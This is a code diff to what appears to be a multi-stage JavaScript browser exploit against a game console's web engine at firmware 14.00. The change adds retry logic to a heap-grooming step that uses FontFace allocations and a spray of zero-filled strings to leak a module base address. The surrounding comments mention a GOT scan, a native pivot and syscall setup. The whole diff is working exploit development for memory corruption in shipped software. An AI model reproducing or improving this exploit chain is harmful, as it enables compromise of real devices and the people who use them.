@@ -2,6 +2,10 @@
 // Reads for locate_stage + the 64 KiB GOT scan + the native pivot/syscall setup
 // consume more than the old 160 P45 cycles; 256 leaves headroom without tripling canvas count.
 const FR_MAX_CYCLES = 256;
+// Stage-1 leak is one-shot upstream: groom + 400 zero-strings, one scan 100 ms
+// later, then abort. The spray landing is a heap-layout lottery, so retry the
+// whole groom with a fresh font family up to FR_LEAK_TRIES times before giving up.
+const FR_LEAK_TRIES = 5;
 // Per-firmware constants. The 14.00 values were measured on a retail 14.00
 // console (2026-12-22) relative to the module base leaked by the corrupted
 // object's vtable; that base was cross-confirmed by two independent
@@ -56,6 +60,8 @@ let fr_client_index = 0;
 let fr_walk_mode = 'CHECK';
 let fr_current_client = null;
 let fr_handoff = null;
+let fr_leak_try = 0;
+let fr_fam1 = 'FR1';
 
 function fr_u32(s, o) {
   return (s.charCodeAt(o) | (s.charCodeAt(o + 1) << 8) | (s.charCodeAt(o + 2) << 16) | (s.charCodeAt(o + 3) << 24)) >>> 0;
@@ -605,12 +611,16 @@ function fr_init_stage_two() {
 }
 
 function fr_init_stage_one() {
-  const face1 = new FontFace('FR1', 'local(serif)');
+  fr_leak_try++;
+  // A new family name forces a fresh CSSFontFaceSet/FontRanges allocation, which
+  // is what the groom needs; reusing 'FR1' would just re-find the old face.
+  fr_fam1 = fr_leak_try === 1 ? 'FR1' : 'FR1_' + fr_leak_try;
+  const face1 = new FontFace(fr_fam1, 'local(serif)');
   fr_stage = 1;
   face1.loaded;
   document.fonts.add(face1);
   try {
-    fr_ctx[0].font = '10px FR1';
+    fr_ctx[0].font = '10px ' + fr_fam1;
     fr_ctx[0].measureText('a');
     fr_log('S1-OK', 'ok');
   } catch (e) {
@@ -640,9 +650,15 @@ function fr_init_stage_one() {
       }
     }
     if (!cand) {
-      fr_abort('no-leak');
+      fr_log('S1-MISS', 'try=' + fr_leak_try + '|strings=' + fr_spray[0].length);
+      if (fr_leak_try >= FR_LEAK_TRIES) {
+        fr_abort('no-leak');
+        return;
+      }
+      fr_init_stage_one();
       return;
     }
+    fr_log('S1-HIT', 'try=' + fr_leak_try + '|strings=' + fr_spray[0].length + '|slot=' + fr_hit_string);
     fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
     fr_init_stage_two();
   }, 100);
@@ -670,8 +686,9 @@ function fr_prepare() {
       fr_log('S' + s + '-G', 'f');
       try {
         if (s === 1) {
-          fr_inner_sizes('FR1', fr_keep[0], 'S1', 'a');
+          fr_inner_sizes(fr_fam1, fr_keep[0], 'S1', 'a');
           for (let i = 0; i < 400; i++) fr_spray[0].push(String.fromCharCode(0).repeat(824));
+          fr_log('S1-SPRAY', 'try=' + fr_leak_try + '|fam=' + fr_fam1 + '|strings=' + fr_spray[0].length);
         } else if (s === 2) {
           fr_inner_sizes('FR2', fr_keep[1], 'S2', 'a');
           fr_make_forge_spray(fr_s_alloc_lo, fr_s_alloc_hi, 400, fr_spray[1]);
